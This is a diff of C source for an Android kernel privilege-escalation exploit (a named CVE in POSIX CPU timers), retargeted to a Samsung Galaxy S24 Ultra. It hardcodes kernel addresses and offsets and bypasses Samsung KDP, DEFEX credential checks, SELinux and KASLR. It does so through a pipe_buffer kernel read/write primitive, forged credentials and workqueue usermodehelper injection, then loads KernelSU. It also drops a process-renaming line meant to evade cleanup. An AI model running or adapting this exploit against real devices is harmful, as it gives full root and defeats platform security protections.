@@ -1,15 +1,18 @@
 /*
  * CVE-2026-98260 - posix cpu timers: uid-0 shell + KernelSU late-load
- * Target : Xiaomi aurora (SM8650), Android 14
- * Kernel : 6.1.75-android14-11-gfa9b7054770e-mi
- * Build  : AQ3A.240627.003
+ * Target : Samsung Galaxy S24 Ultra (SM-S928U1, e3q), Android 17
+ * Kernel : 6.1.162-android14-11-34343818-abS928USQU6EZJD
+ * Image  : EZIF boot.img.lz4 patched with boot.img.p; kernel banner reports
+ *          #1 SMP PREEMPT Tue Oct 27 06:00:58 UTC 2026
  * SELinux: Enforcing
  * Patches: absent
  * Mitig. : KASLR=on SMEP=on SMAP=on PAN=on; KASAN compiled but disabled
  *
- * Ported from the 6.12.69 (android16-6) profile.  Every address and struct
- * offset below was re-derived from this image's .symtab, .BTF and
- * disassembly; the 6.1 cred layout differs (4-byte usage, uid at 4), the
+ * Ported from the 6.12.69 (android16-6) profile.  EZJD kallsyms were
+ * extracted from the patched boot image and the exploit's static symbol
+ * addresses compare equal to EZIF.  BTF-derived structure/cache offsets below
+ * are retained from the EZIF analysis because this boot image does not carry
+ * BTF.  The 6.1 cred layout differs (4-byte usage, uid at 4), the
  * fake erase must stay self-parent so the exit loop's rb_next() returns
  * NULL, and uid/euid need two repair writes afterwards.
  *
@@ -73,15 +76,164 @@
 #define VMA_COUNT 50000
 #define HELPER_STACK (1 << 20)
 #define LOCKERS 3
+#define PAGE 4096UL
 #define SOCKBUF 8192
 
-/* All kernel-build-specific constants (sites, cache sizes, struct offsets,
- * link-time symbols) live in offsets.h; only exploit tuning stays here. */
-#include "offsets.h"
+/* EZJD 6.1.162: do_timer_create+0xa8, return address of the
+ * kmem_cache_alloc(posix_timers_cache, GFP_KERNEL|__GFP_ZERO) call. */
+#define STATIC_TIMER_SITE 0xffffffc008193940ULL
+#define TIMER_SITE_LOW21 0x193940ULL
+/* posix_timers_cache object: sizeof(struct k_itimer) on this build.
+ * The cache has no SLAB_HWCACHE_ALIGN, so bytes_req == bytes_alloc. */
+#define TIMER_ALLOC 0x108ULL
 
-/* (selinux_state / panic_on_warn / workqueue-UMH constants: offsets.h) */
-/* (umh struct layouts + ROOT_UMH_* page slots: offsets.h) */
-/* (DEFEX creds_hash, cred/task field offsets, init_* symbols: offsets.h) */
+/* cred_jar: sizeof(struct cred) (176) and the HWCACHE_ALIGN bytes_alloc. */
+#define CRED_REQ 0xb0ULL
+#define CRED_ALLOC 0xc0ULL
+/* Samsung KDP's ro-cred cache (kdp_cred_init kmem_cache_create size 0xd0):
+ * prepare_ro_creds() moves the live task->cred onto one of these right
+ * after prepare_exec_creds(), so the 0xc0 object is already stale. */
+#define CRED_ALLOC_KDP 0xd0ULL
+
+/* EZJD 6.1.162 link-time addresses (extracted kallsyms).  Struct/cache
+ * layout constants remain from the prior EZIF BTF/disassembly analysis. */
+#define SELINUX_STATE_STATIC 0xffffffc00a542618ULL
+#define PANIC_ON_WARN_STATIC 0xffffffc00a25ac08ULL
+/*
+ * Samsung KDP: security_integrity_current() panics with
+ * "KDP CRED PROTECTION VIOLATION" when task->cred is not a KDP-tracked
+ * cred.  With kdp_enable == 0 every kdp_* cred helper falls back to
+ * cred->usage and security_integrity_current() skips the check, so the
+ * fake cred survives the wake.  Address from the EZJD extracted kallsyms
+ * (kallsyms kdp_enable - 0x90000 boot slide).
+ */
+#define KDP_ENABLE_STATIC 0xffffffc0097c5f18ULL
+/* Kernel image mapping: link-time VA base and the physical load address
+ * reported by the boot chain.  KDP protects the image alias of its control
+ * page, but the linear-map alias of the same physical page is writable. */
+#define KERNEL_VA_BASE 0xffffffc008000000ULL
+#define KERNEL_PHYS_LOAD 0xa8000000ULL
+/*
+ * workqueue UMH injection (fusion-s24u install_workqueue_umh_root, ported
+ * to this 6.1 kernel's offsets).  A fake work_struct whose func is
+ * call_usermodehelper_exec_work is linked into the idle system_unbound_wq
+ * pool worklist; the kernel then spawns our helper as a legitimate root
+ * usermodehelper, which sidesteps Samsung DEFEX entirely (no cred forgery
+ * for it to catch).  Offsets verified against vmlinux.elf disasm:
+ *   wq->dfl_pwq 0x110 (a2+272 in __queue_work)
+ *   pwq->pool 0x00, pwq->wq 0x08, pwq->work_color 0x10 (dword+16),
+ *   pwq->nr_in_flight 0x1c+4*color, pwq->nr_active 0x5c, max_active 0x60
+ *   pool->worklist 0x28, pool->nr_idle 0x20 (v3+32 in process_one_work)
+ *   work->data 0x00 (pwq|color<<4|5), work->entry 0x08, work->func 0x18
+ */
+#define SYSTEM_UNBOUND_WQ_STATIC 0xffffffc00a25ac60ULL
+#define UMH_EXEC_WORK_STATIC 0xffffffc0080d3be0ULL
+/*
+ * Runtime workqueue heap addresses captured from a successful EZIF CVE-43499
+ * UMH run.  They are not encoded in boot.img and have NOT been independently
+ * confirmed on EZJD; validate them at runtime before relying on the UMH path.
+ */
+#define UMH_WQ_ADDR 0xffffff8001cf9e00ULL
+#define UMH_POOL_ADDR 0xffffff80629f7c00ULL
+/* pipe read primitive: fake pipe_buffer ops and the struct page array base
+ * (arm64 VMEMMAP_START; memstart_addr is the payload's 0x80000000). */
+#define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00922ad50ULL
+#define VMEMMAP_BASE 0xfffffffe00000000ULL
+#define MEMSTART_ADDR 0x80000000ULL
+#define LINEAR_MAP_BASE 0xffffff7f80000000ULL
+#define STRUCT_PAGE_SIZE 0x40ULL
+#define PIPE_INFO_BUF_OFF 0xa8
+#define PIPE_BUF_FAKE_OFF 0x28
+#define WQ_DFL_PWQ_OFF 0x110
+#define PWQ_POOL_OFF 0x00
+#define PWQ_WQ_OFF 0x08
+#define PWQ_WORK_COLOR_OFF 0x10
+#define PWQ_NR_IN_FLIGHT_OFF 0x1c
+#define PWQ_NR_ACTIVE_OFF 0x5c
+#define PWQ_MAX_ACTIVE_OFF 0x60
+#define POOL_WORKLIST_OFF 0x28
+#define WORK_DATA_OFF 0x00
+#define WORK_ENTRY_OFF 0x08
+#define WORK_FUNC_OFF 0x18
+/*
+ * subprocess_info / completion layouts (fusion-s24u root.c, layout matches
+ * this kernel's struct subprocess_info: work(48) complete path argv envp
+ * wait retval init cleanup data).
+ */
+struct umh_completion
+{
+    unsigned done;
+    unsigned pad0;
+    unsigned lock;
+    unsigned pad1;
+    unsigned long long next;
+    unsigned long long prev;
+};
+struct umh_kernel_data
+{
+    struct umh_completion completion; /* 32 */
+    char path[256];                  /* the helper binary to exec */
+    char arg[16];                    /* "--umh" */
+    char uid[16];                    /* decimal client uid */
+    unsigned long long argv[4];
+    unsigned long long envp[1];
+};
+struct umh_subprocess_info
+{
+    unsigned char work[48]; /* work_struct: data/entry/func */
+    unsigned long long complete;
+    unsigned long long path;
+    unsigned long long argv;
+    unsigned long long envp;
+    int wait;
+    int retval;
+    unsigned long long init;
+    unsigned long long cleanup;
+    unsigned long long data;
+};
+#define ROOT_UMH_WORK_OFF 0x0    /* fake work/subprocess_info at page start so
+                                  * call_usermodehelper_exec_work()'s
+                                  * kfree(sub_info) frees the real object */
+#define ROOT_UMH_DATA_OFF 0x800  /* umh_kernel_data inside the reclaimed page */
+#define ROOT_UMH_PWQ_OFF 0xa00   /* fake pool_workqueue inside the page */
+#define ROOT_UMH_PATH "/data/local/tmp/w/uhexec"
+/*
+ * DEFEX credential-violation bypass: task_defex_check_creds() calls
+ * get_task_creds(), which looks the task up in creds_fast_hash
+ * (0xffffffc00a5c6d08, .data — writable, unlike the creds_fast_hash_ready
+ * gate in rodata).  A NULL bucket entry makes get_task_creds return
+ * stored uid 0, which matches the forged uid 0, so check_creds returns 0
+ * (no violation) via the +0x740 path ("mov w0, wzr; ret", verified).
+ * creds_hash is an 8-byte pointer array indexed directly by pid when
+ * pid <= 0x8000.
+ */
+#define CREDS_FAST_HASH_STATIC 0xffffffc00a5c6d08ULL
+#define CRED_UID_OFF 0x4ULL
+/* securebits: clearing it drops Android's SECURE_NOROOT, so an euid=0
+ * exec grants the bounding-set capabilities again. */
+#define CRED_SECUREBITS_OFF 0x24ULL
+
+/* task_struct::cred and dup_task_struct()'s task_struct_cachep call site. */
+#define OFF_TASK_CRED 0x838ULL
+#define TASK_ALLOC_LOW21 0xac27cULL
+#define TASK_ALLOC_BYTES 0x12c0ULL
+/* Unslid call sites (from vmlinux.elf): prepare_creds' kmem_cache_alloc
+ * return address and dup_task_struct's kmem_cache_alloc_node return
+ * address.  The runtime slide is 64KB-granular, so sites are matched as
+ * site_static + slide. */
+#define CRED_SITE_STATIC 0xffffffc0080e5308ULL
+#define TASK_SITE_STATIC 0xffffffc0080ac27cULL
+#define FULLCAP 0x1ffffffffffULL
+
+/* Link-time symbols for the fake cred's refcounted sub-objects. */
+#define ROOT_USER_STATIC 0xffffffc00a280ac0ULL
+#define INIT_USER_NS_STATIC 0xffffffc00a280830ULL
+#define INIT_UCOUNTS_STATIC 0xffffffc00a282298ULL
+#define INIT_GROUPS_STATIC 0xffffffc00a281de0ULL
+/* Only capability/selinux/integrity are built in and only SELinux wants a
+ * cred blob, so lsm_set_blob_sizes() leaves its offset at 0. */
+#define SELINUX_BLOB_OFF 0x0ULL
+#define SELINUX_SID_KERNEL 1U
 
 #define CHILD_HELLO 0x52445931
 #define CHILD_MAGIC 0x50474552
@@ -105,6 +257,16 @@ static unsigned long long g_base;
 static unsigned long long g_slide;
 static int g_slide_set;
 static int g_held;
+static unsigned long long g_pipe_addr;
+static unsigned long long g_pipe_bufs;
+static unsigned long long g_pipe_target_page;
+static unsigned int g_pipe_target_off;
+static int g_pipe_self;
+static unsigned long long g_read_addr;
+static int g_pipe_write;
+static int g_umh_pipe;
+static int g_umh_dry;
+static unsigned long long g_umh_wq, g_umh_pwq, g_umh_pool;
 /*
  * True while the root child runs with task->cred pointing into the fake
  * pool page: that page must not be freed (park_forever skips the drain).
@@ -114,21 +276,6 @@ static int g_fake_stage;
 static unsigned long long g_child_task;
 static int g_umh_stage;
 static unsigned g_t_page_alloc, g_t_page_free;
-
-/* pipe_buffer kernel r/w primitive + UMH injection state. */
-static unsigned long long g_pipe_addr;        /* leaked pipe_inode_info */
-static unsigned long long g_pipe_bufs;        /* its original bufs array */
-static unsigned long long g_pipe_target_page; /* vmemmap struct page * */
-static unsigned int g_pipe_target_off;
-static int g_pipe_self;
-static int g_pipe_write;
-static int g_umh_pipe;
-static int g_umh_dry;
-static unsigned long long g_umh_wq, g_umh_pwq, g_umh_pool;
-/* Running kernel image phys base (unslid base + slide) and DRAM phys
- * base; see offsets.h. */
-static unsigned long long g_kimage_phys;
-static unsigned long long g_memstart = MEMSTART_ADDR;
 
 static void logf(const char *fmt, ...);
 
@@ -154,19 +301,7 @@ static void slab_usage(const char *tag)
 
 static void logf(const char *fmt, ...)
 {
-    /* [+ms] elapsed-since-first-log prefix: makes the per-stage cost
-     * (leak, each plant, each repair, late-load) visible in the log so
-     * the slow spots can be measured instead of guessed. */
-    static struct timespec t0;
-    struct timespec now;
     va_list ap;
-
-    clock_gettime(CLOCK_MONOTONIC, &now);
-    if (!t0.tv_sec)
-        t0 = now;
-    long long ms = (long long)(now.tv_sec - t0.tv_sec) * 1000LL +
-                   (long long)(now.tv_nsec - t0.tv_nsec) / 1000000LL;
-    printf("[+%5lld.%03llds] ", ms / 1000LL, ms % 1000LL);
 
     va_start(ap, fmt);
     vprintf(fmt, ap);
@@ -205,108 +340,39 @@ static unsigned long long u64(const unsigned char *b, size_t o)
 
 static void enable_events(void)
 {
-    /*
-     * The per-cpu trace buffer defaults to a few kB and the kmem events
-     * flood it in milliseconds on a busy system, which starves every scan
-     * (discover_page_types sees partial alloc/free pairs).  Grow it first
-     * so the payload is self-contained instead of relying on the app to
-     * have done it.
-     */
-    wr(TR "/buffer_size_kb", "8192\n");
-    /*
-     * Event triggers persist in tracefs across runs (and even reboots of
-     * the tracing state), and re-registering a trigger that already exists
-     * fails with EEXIST.  A leftover "disable_event:kmem:kmalloc" from an
-     * earlier run keeps firing on rss_stat and silently turns the pipe
-     * leak blind, so remove every form first (ignore failures), then
-     * register the enables.  The bare syntax is correct; the ":unlimited"
-     * suffix is just how tracefs displays the parsed trigger count.
-     */
     static const char *evs[] = {
-        "!disable_event:kmem:kmalloc\n",
-        "!disable_event:kmem:kmem_cache_alloc\n",
-        "!disable_event:kmem:kmem_cache_alloc_node\n",
-        "!disable_event:kmem:mm_page_free\n",
-        "!disable_event:kmem:mm_page_alloc\n",
-        "!enable_event:kmem:kmem_cache_alloc\n",
-        "!enable_event:kmem:kmem_cache_alloc_node\n",
-        "!enable_event:kmem:mm_page_free\n",
-        "!enable_event:kmem:mm_page_alloc\n",
-        "!enable_event:kmem:kmalloc\n",
         "enable_event:kmem:kmem_cache_alloc\n",
         /* dup_task_struct() allocates via kmem_cache_alloc_node; without
          * this event the child task_struct address is never traced. */
         "enable_event:kmem:kmem_cache_alloc_node\n",
         "enable_event:kmem:mm_page_free\n",
         "enable_event:kmem:mm_page_alloc\n",
+        /* pipe_inode_info is kmalloc(0xb8) (kmalloc-192); enable the
+         * kmalloc tracepoint (in the kmem group) so the pipe leak can see
+         * it. */
+        "enable_event:kmem:kmalloc\n",
     };
     for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
         wr(TR "/events/kmem/rss_stat/trigger", evs[i]);
 }
 
-/*
- * kmem:kmalloc is deliberately not enabled globally: it fires for every
- * kmalloc on the system and floods the trace buffer, which buries the
- * page events discover_page_types needs.  The pipe leak wants it for a
- * few milliseconds only (pipe_inode_info is a kmalloc object).  Switching
- * between the enable and disable trigger forms needs the other form
- * removed first -- re-registering conflicts with EEXIST.
- */
 static void set_pipe_events(int on)
 {
-    const char *want = on ? "enable_event:kmem:kmalloc\n"
-                          : "disable_event:kmem:kmalloc\n";
+    static const char *names[] = {"kmalloc", "mm_page_alloc",
+                                  "mm_page_free"};
+    char cmd[128];
 
-    /*
-     * Switching between the enable and disable trigger forms needs the
-     * other form removed first (re-registering conflicts with EEXIST),
-     * and the whole dance is verified from the trigger file: a leftover
-     * trigger from a killed run silently keeps kmalloc off and the pipe
-     * leak then sees nothing.
-     */
-    for (int t = 0; t < 3; t++)
+    for (unsigned i = 0; i < sizeof(names) / sizeof(names[0]); i++)
     {
-        FILE *f;
-        char line[128];
-        int ok = 0;
-
-        wr(TR "/events/kmem/rss_stat/trigger",
-           on ? "!disable_event:kmem:kmalloc\n"
-              : "!enable_event:kmem:kmalloc\n");
-        wr(TR "/events/kmem/rss_stat/trigger",
-           on ? "!enable_event:kmem:kmalloc\n"
-              : "!disable_event:kmem:kmalloc\n");
-        wr(TR "/events/kmem/rss_stat/trigger", want);
-        f = fopen(TR "/events/kmem/rss_stat/trigger", "r");
-        if (f)
-        {
-            while (fgets(line, sizeof(line), f))
-                if (!strncmp(line, want, strlen(want) - 1))
-                    ok = 1;
-            fclose(f);
-        }
-        if (ok)
-        {
-            /*
-             * The trigger only takes effect on the next rss_stat event;
-             * force one so the enable/disable lands before the traced
-             * window instead of somewhere inside it.
-             */
-            void *q = mmap(NULL, PAGE, PROT_READ | PROT_WRITE,
-                           MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-            if (q != MAP_FAILED)
-            {
-                *(volatile char *)q = 1;
-                munmap(q, PAGE);
-            }
-            usleep(1000);
-            return;
-        }
-        logf("[!] kmalloc trigger %s not registered, retry %d\n",
-             on ? "enable" : "disable", t + 1);
-        usleep(20000);
+        if (on)
+            snprintf(cmd, sizeof(cmd),
+                     "enable_event:kmem:%s:unlimited\n", names[i]);
+        else
+            snprintf(cmd, sizeof(cmd), "disable_event:kmem:%s\n", names[i]);
+        wr(TR "/events/kmem/rss_stat/trigger", cmd);
     }
 }
+
 
 static void drain_cpu(int cpu)
 {
@@ -441,32 +507,44 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
                             unsigned long long *site_out,
                             unsigned long long *ptr_out)
 {
-    int found = 0;
+    int found = 0, kdp_found = 0, site_set = 0;
 
     for (size_t i = 16; i + 24 <= n; i += 4)
     {
-        unsigned long long site, ptr;
+        unsigned long long site, ptr, req, alloc;
 
         if (u32(b, i - 12) != (unsigned)pid)
             continue;
         ptr = u64(b, i);
-        if (!is_kernel_ptr(ptr) || u64(b, i + 8) != CRED_REQ ||
-            u64(b, i + 16) != CRED_ALLOC)
+        req = u64(b, i + 8);
+        alloc = u64(b, i + 16);
+        if (!is_kernel_ptr(ptr) ||
+            (req != CRED_REQ && req != CRED_ALLOC_KDP) ||
+            (alloc != CRED_ALLOC && alloc != CRED_ALLOC_KDP))
             continue;
         site = u64(b, i - 8);
         if (!is_kernel_ptr(site))
             continue;
-        logf("  [credscan] cred=%#llx site_low=%#llx (n=%d)\n", ptr,
-             site & 0x1fffff, found);
+        logf("  [credscan] cred=%#llx site_low=%#llx req=%#llx alloc=%#llx "
+             "(n=%d)\n", ptr, site & 0x1fffff, req, alloc, found);
         /*
-         * Keep the FIRST allocation: it is prepare_exec_creds(), the cred
-         * that commit_creds() installs as the child's live cred.  Later
-         * same-size allocs from the child are transient (alloc/free churn)
-         * and are already freed when the write fires.
+         * Keep the FIRST normal-cred (0xc0) call site: it is
+         * prepare_exec_creds(), used to derive the KASLR slide.  For the
+         * live credential prefer the Samsung KDP ro-cred from the 0xd0
+         * cache that prepare_ro_creds() installs during commit_creds.
          */
-        if (!found)
+        if (alloc == CRED_ALLOC && !site_set)
         {
             *site_out = site;
+            site_set = 1;
+        }
+        if (alloc == CRED_ALLOC_KDP)
+        {
+            *ptr_out = ptr;
+            kdp_found = 1;
+        }
+        else if (!kdp_found)
+        {
             *ptr_out = ptr;
         }
         found++;
@@ -474,48 +552,7 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
     return found;
 }
 
-static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
-                            unsigned long long *out,
-                            unsigned long long expect_site)
-{
-    int found = 0;
-
-    for (size_t i = 8; i + 32 <= n; i += 4)
-    {
-        unsigned long long site, ptr, req, alloc;
-
-        if (u32(b, i - 4) != (unsigned)pid)
-            continue;
-        site = u64(b, i);
-        /*
-         * The KASLR slide on this kernel has 64KB granularity, so a
-         * hard-coded low-21-bit filter never matches.  Match the exact
-         * runtime call site instead: dup_task_struct's
-         * kmem_cache_alloc_node return address plus this boot's slide.
-         */
-        if (expect_site && site != expect_site)
-            continue;
-        ptr = u64(b, i + 8);
-        req = u64(b, i + 16);
-        alloc = u64(b, i + 24);
-        if (!is_kernel_ptr(ptr))
-            continue;
-        /* task_struct_cachep object_size is sizeof(struct task_struct),
-         * 0x12c0; it is 64-byte aligned so bytes_alloc is the same. */
-        if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES)
-            continue;
-        *out = ptr;
-        found++;
-    }
-    return found;
-}
-
-/*
- * pipe_inode_info leak for the pipe_buffer r/w primitive: after pipe() the
- * kmem trace shows kmalloc(pipe_inode_info) (req 0xb8 / alloc 0xc0) and
- * the bufs array (req 0x280).  Both addresses are needed: the plant
- * repoints pipe->bufs, and the restore writes the original back.
- */
+/* Leak the pipe_inode_info address from the kmalloc/kmem trace. */
 static void scan_pipe_alloc(const unsigned char *b, size_t n, int pid)
 {
     for (size_t i = 16; i + 24 <= n; i += 4)
@@ -578,25 +615,40 @@ static int scan_page_alloc_pfns(const unsigned char *b, size_t n, int pid,
     return found;
 }
 
-/*
- * The kernel image's physical load address (unslid base + slide) is a
- * bootloader constant; see offsets.h.  It is validated read-only by the
- * umh dry-run candidate loop instead of being parsed at runtime.
- */
-
-/* vmemmap struct page pointer for a linear-map address. */
-static unsigned long long spage_of_linear(unsigned long long addr)
+static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
+                            unsigned long long *out,
+                            unsigned long long expect_site)
 {
-    unsigned long long phys = addr - g_base;
-    unsigned long long pfn = phys >> 12;
+    int found = 0;
 
-    return VMEMMAP_BASE + (pfn - (g_memstart >> 12)) * STRUCT_PAGE_SIZE;
-}
+    for (size_t i = 8; i + 32 <= n; i += 4)
+    {
+        unsigned long long site, ptr, req, alloc;
 
-/* Linear-map alias of a kernel-image symbol (slide included via iomem). */
-static unsigned long long alias_of_kimg(unsigned long long sym)
-{
-    return g_base + g_kimage_phys + (sym - KERNEL_VA_BASE);
+        if (u32(b, i - 4) != (unsigned)pid)
+            continue;
+        site = u64(b, i);
+        /*
+         * The KASLR slide on this kernel has 64KB granularity, so a
+         * hard-coded low-21-bit filter never matches.  Match the exact
+         * runtime call site instead: dup_task_struct's
+         * kmem_cache_alloc_node return address plus this boot's slide.
+         */
+        if (expect_site && site != expect_site)
+            continue;
+        ptr = u64(b, i + 8);
+        req = u64(b, i + 16);
+        alloc = u64(b, i + 24);
+        if (!is_kernel_ptr(ptr))
+            continue;
+        /* task_struct_cachep object_size is sizeof(struct task_struct),
+         * 0x12c0; it is 64-byte aligned so bytes_alloc is the same. */
+        if (req != TASK_ALLOC_BYTES && alloc != TASK_ALLOC_BYTES)
+            continue;
+        *out = ptr;
+        found++;
+    }
+    return found;
 }
 
 static int scan_page_free(const unsigned char *b, size_t n,
@@ -834,20 +886,40 @@ static unsigned long long calibrate_base(unsigned char *raw)
     {
         int c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, NULL);
 
-        for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
+        /*
+         * The page_alloc/page_free event ids are per-boot and the
+         * discover_page_types() first/second heuristic occasionally swaps
+         * them (the same pfn was freed earlier by another task).  If no
+         * order-1 alloc is found, swap the ids and rescan the same buffer.
+         */
+        for (int pass = 0; pass < 2 && rn == 0; pass++)
         {
-            unsigned long long pfn = u64(raw, i);
+            if (pass)
+            {
+                unsigned tmp = g_t_page_alloc;
 
-            if (pfn >= (1ULL << 26) || (int)u32(raw, i + 8) != 1 ||
-                u32(raw, i - 4) != (unsigned)me ||
-                (u32(raw, i - 8) & 0xffff) != g_t_page_alloc)
-                continue;
-            if (rn == 64)
-                memmove(recent, recent + 1, 63 * sizeof(recent[0])), rn--;
-            recent[rn++] = pfn;
+                g_t_page_alloc = g_t_page_free;
+                g_t_page_free = tmp;
+                logf("[+] page event ids swapped: alloc=%u free=%u\n",
+                     g_t_page_alloc, g_t_page_free);
+            }
+            rn = 0;
+            for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
+            {
+                unsigned long long pfn = u64(raw, i);
+
+                if (pfn >= (1ULL << 26) ||
+                    (int)u32(raw, i + 8) != 1 ||
+                    u32(raw, i - 4) != (unsigned)me ||
+                    (u32(raw, i - 8) & 0xffff) != g_t_page_alloc)
+                    continue;
+                if (rn == 64)
+                    memmove(recent, recent + 1, 63 * sizeof(recent[0])), rn--;
+                recent[rn++] = pfn;
+            }
         }
-        logf("[base-diag] made=%d timer_allocs(c)=%d order1_pfn(rn)=%d page_alloc_id=%u\n",
-             made, c, rn, g_t_page_alloc);
+        logf("[base-diag] made=%d timer_allocs(c)=%d order1_pfn(rn)=%d "
+             "page_alloc_id=%u\n", made, c, rn, g_t_page_alloc);
         for (int i = 0; i < c; i++)
         {
             unsigned long long slab = ptrs[i] & ~0x1fffULL;
@@ -1162,8 +1234,6 @@ static void park_forever(const char *why)
     signal(SIGHUP, SIG_IGN);
     signal(SIGINT, SIG_IGN);
     (void)setsid();
-    /* Drop the obvious exploit name so cleanup sweeps do not target us. */
-    (void)prctl(PR_SET_NAME, "ksuhelperd", 0, 0, 0);
     for (;;)
         pause();
 }
@@ -1215,64 +1285,10 @@ static void write_ksu_script(void)
         "#!/system/bin/sh\n"
         "echo \"[ksu] begin uid=$(id -u) enf=$(getenforce)\"\n"
         "echo \"[ksu] ctx=$(cat /proc/self/attr/current 2>/dev/null)\"\n"
-        /* The parent only frees the spray pool (the forged cred lives in
-         * one of those pages) when this marker reads "done". */
-        "echo pending > /data/local/tmp/samtimer/cleanup.ok\n"
-        /* Safe-mode toggle: read the app's SharedPreferences XML directly
-         * (DirtyFrag pattern) instead of a relay marker the app stages --
-         * one source of truth, nothing to stage or race, the state is live
-         * at stage time.  The pref is absent until the user first toggles
-         * the switch, so untouched installs get no side effects; value
-         * true blocks (disable flag in every module dir + parked script
-         * dirs), an existing-but-false pref restores.  A bad module or a
-         * service.d script boot-loops the device, so this runs first, in
-         * the forged root (init) context, even before the late-load -- if
-         * the load fails anyway the markers still land and the next boot
-         * is clean.  The kernelsu module dir itself is never disabled --
-         * the chain re-establishes root every boot via late-load and does
-         * not depend on the dir.  (CE prefs: readable once the user is
-         * unlocked, which the 3-minute settle window makes the norm.) */
-        "PF=/data/user/0/com.roottimer.app/shared_prefs/roottimer_prefs.xml\n"
-        "if [ -r \"$PF\" ] && grep -q 'safe_mode' \"$PF\" 2>/dev/null; then\n"
-        "  if grep -q '<boolean name=\"safe_mode\" value=\"true\"' \"$PF\"; then\n"
-        "    if [ -d /data/adb/modules ]; then\n"
-        "      for d in /data/adb/modules/*/; do\n"
-        "        id=${d%/}; id=${id##*/}\n"
-        "        [ \"$id\" = kernelsu ] && continue\n"
-        "        touch \"${d}disable\"\n"
-        "        echo \"[safe] module disabled: $id\"\n"
-        "      done\n"
-        "    fi\n"
-        "    for s in post-fs-data.d service.d; do\n"
-        "      [ -d \"/data/adb/$s\" ] && mv \"/data/adb/$s\" \"/data/adb/$s.disabled-by-samtimer\" && echo \"[safe] $s parked\"\n"
-        "    done\n"
-        "    echo '[safe] modules + script dirs blocked'\n"
-        "  elif grep -q '<boolean name=\"safe_mode\"' \"$PF\"; then\n"
-        "    for d in /data/adb/modules/*/; do\n"
-        "      rm -f \"${d}disable\"\n"
-        "    done\n"
-        "    for s in post-fs-data.d service.d; do\n"
-        "      [ -d \"/data/adb/$s.disabled-by-samtimer\" ] || continue\n"
-        "      if [ -d \"/data/adb/$s\" ]; then\n"
-        "        cp -r \"/data/adb/$s.disabled-by-samtimer/.\" \"/data/adb/$s/\"\n"
-        "        rm -rf \"/data/adb/$s.disabled-by-samtimer\"\n"
-        "      else\n"
-        "        mv \"/data/adb/$s.disabled-by-samtimer\" \"/data/adb/$s\"\n"
-        "      fi\n"
-        "      echo \"[safe] $s restored\"\n"
-        "    done\n"
-        "    echo '[safe] modules + script dirs restored'\n"
-        "  fi\n"
-        "fi\n"
-        "KSUD=/data/local/tmp/samtimer/ksud\n"
+        "KSUD=/data/local/tmp/w/ksud\n"
         "[ -x \"$KSUD\" ] || KSUD=/data/local/tmp/ksud\n"
         "if [ ! -x \"$KSUD\" ]; then echo '[ksu] ksud missing'; exit 1; fi\n"
         "echo \"[ksu] ksud=$KSUD size=$(stat -c %s \"$KSUD\" 2>/dev/null)\"\n"
-        /* Version marker for the app's status card (matches "version=ksud").
-         * Through the bind mount only: a direct ksud exec is KDP-killed.
-         * The C side sets the mount up before this script runs. */
-        "V=$(/system/bin/logcat --version 2>/dev/null | head -1)\n"
-        "case \"$V\" in *ksud*|*kernelsu*) echo \"[ksu] version=$V\" ;; esac\n"
         /* late-load registers the module asynchronously; probe with a
          * settle delay like the reference does (sleep before grep). */
         "live() { sleep 1; grep -qi kernelsu /proc/modules 2>/dev/null "
@@ -1281,8 +1297,6 @@ static void write_ksu_script(void)
         "echo \"[ksu] live_initial=$LIVE\"\n"
         "if [ \"$LIVE\" = yes ]; then\n"
         "  echo '[ksu] already_live'\n"
-        /* Nothing new was spawned with the forged cred on this path. */
-        "  echo done > /data/local/tmp/samtimer/cleanup.ok\n"
         "  exit 0\n"
         "fi\n"
         /* If the C-side bind mount worked, /system/bin/logcat IS ksud
@@ -1295,12 +1309,12 @@ static void write_ksu_script(void)
         "grep -qiE 'ksud|kernelsu'; then\n"
         "  echo '[ksu] bind mount active, exec via logcat path'\n"
         "  /system/bin/logcat late-load "
-        "--package-name com.rifsxd.ksunext\n"
+        "--package-name me.weishu.kernelsu\n"
         "  RC=$?\n"
         "else\n"
         "  echo '[ksu] no bind mount; direct exec (KDP may kill)'\n"
         "  \"$KSUD\" late-load "
-        "--package-name com.rifsxd.ksunext\n"
+        "--package-name me.weishu.kernelsu\n"
         "  RC=$?\n"
         "fi\n"
         "echo \"[ksu] late-load rc=$RC\"\n"
@@ -1311,54 +1325,11 @@ static void write_ksu_script(void)
         "done\n"
         "if grep -q '^kernelsu ' /proc/modules; then "
         "echo '[ksu] module live'; else echo '[ksu] module NOT live'; fi\n"
-        /*
-         * Cleanup -- the forged cred (a node in the reclaimed spray page)
-         * is inherited by anything forked from this worker, including the
-         * ksud daemon the late-load stages spawn.  The parent frees the
-         * spray pool after this script returns, so a survivor would keep
-         * a cred pointer into freed memory -- touched later it corrupts
-         * arbitrary kernel memory.  Distinguish by SELinux context: a
-         * forged-cred process reads "kernel" from /proc/self/attr/current,
-         * while a daemon respawned by init or started by the manager
-         * through the driver's root_execve carries a real kernel-issued
-         * root cred and reads init/ksu.  Kill only the forged ones (safe:
-         * their cred page is still alive at this point), and allow the
-         * drain to proceed only when none remain.
-         */
-        "echo '[ksu] cleanup: forged-cred sweep'\n"
-        "for p in $(pidof ksud 2>/dev/null); do\n"
-        "  C=$(cat /proc/$p/attr/current 2>/dev/null)\n"
-        "  echo \"[ksu] ksud pid=$p ctx=$C\"\n"
-        "  case \"$C\" in kernel)\n"
-        "    kill -9 $p 2>/dev/null ;;\n"
-        "  esac\n"
-        "done\n"
-        "sleep 1\n"
-        "BAD=0\n"
-        "for p in $(pidof ksud 2>/dev/null); do\n"
-        "  C=$(cat /proc/$p/attr/current 2>/dev/null)\n"
-        "  echo \"[ksu] survivor pid=$p ctx=$C\"\n"
-        "  case \"$C\" in kernel) BAD=1 ;; esac\n"
-        "done\n"
-        "if [ $BAD = 0 ]; then echo '[ksu] no forged-cred holders'; "
-        "else echo '[ksu] WARN: forged-cred holder remains'; fi\n"
